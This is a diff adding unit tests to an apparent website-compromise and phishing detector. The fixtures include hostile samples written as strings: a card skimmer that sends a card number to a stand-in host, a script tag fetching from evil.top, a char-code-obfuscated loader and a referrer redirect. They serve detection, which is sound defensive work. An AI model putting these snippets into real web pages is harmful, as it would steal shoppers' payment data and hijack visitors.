@@ -48,6 +48,13 @@ class SignTests(unittest.TestCase):
         self.assertIn('search_redirect', signs('<script>if(document.referrer.indexOf("google")>-1){window.location="https://x.top"}</script>'))
         self.assertIn('code_after_page', signs('<html><body>hi</body></html>\n<script src="https://evil.top/x.js"></script>'))
 
+    def test_character_codes_that_spell_an_email_link_are_not_scrambled_code(self):
+        # turkiye.gov.tr hides its email address from spam robots this way: '<a href="mailto:...'
+        mail = ','.join(str(ord(c)) for c in '<a href="mailto:iletisim@turkiye.gov.tr">iletisim@turkiye.gov.tr</a>')
+        self.assertNotIn('obfuscated_script', signs(f'<script>document.write(String.fromCharCode({mail}))</script>'))
+        bad = ','.join(str(ord(c)) for c in '<script src="https://evil.top/x.js"></script><script>1</script>')
+        self.assertEqual(signs(f'<script>var s=String.fromCharCode({bad})</script>')['obfuscated_script']['pattern'], 'char_codes')
+
     def test_card_skimmer_needs_an_outside_address(self):
         skimmer = ('<script>var d=document.querySelector("[name=cc_number]").value;'
                    'new Image().src="https://cdn-analytics.top/c?d="+btoa(d)</script>')
@@ -123,6 +130,20 @@ class ListTests(unittest.TestCase):
         report = {'url': 'https://github.com/', 'verdict': 'clean', 'findings': findings, 'crawl': evidence, 'http': {}, 'tls': {}}
         checks = {c['name']: (c['state'], c['result']) for c in plain_web_report(report, source='site')['checks']}
         self.assertEqual(checks['Signs of hacking'], ('ok', 'None found'))
+
+    def test_a_brands_own_site_is_not_judged_as_its_copy(self):
+        from services.file_links import impersonation
+        self.assertIsNone(impersonation('https://cdn.e-devlet.gov.tr/themes/main.js'))  # e-Devlet's own CDN
+        # Its own brand's other domains are trusted (only Akbank can put links on akbank.com); another brand's copy is not.
+        external = {'www.akbanklab.com': ['https://www.akbanklab.com/'], 'garanti-giris.xyz': ['https://garanti-giris.xyz/']}
+        evidence, findings = self.run_patched(site_crawl.assess, found([{'url': 'https://www.akbank.com/', 'status': 'read'}], external),
+                                              9000, lambda url: {'status': 'not_found', 'threat_types': []}, lambda b: {},
+                                              patches=self.lists())
+        self.assertEqual([item['host'] for item in evidence['lookalike_links']], ['garanti-giris.xyz'])
+        prize = 'Kampanya: hemen katıl, ücretsiz hediye kazan! Çekilişe katıl, iPhone kazan. Tebrikler, ödül kazandınız.'
+        _, own = self.run_patched(site_trust.assess, 'https://www.turkcell.com.tr/', 'https://www.turkcell.com.tr/', prize, [], False,
+                                  None, lambda url: {'status': 'not_found', 'threat_types': []}, patches=self.lists())
+        self.assertEqual([f['code'] for f in own], [])
 
     def test_every_new_sentence_is_translated(self):
         for title, sentence in site_crawl.HACK_SIGNS.values():
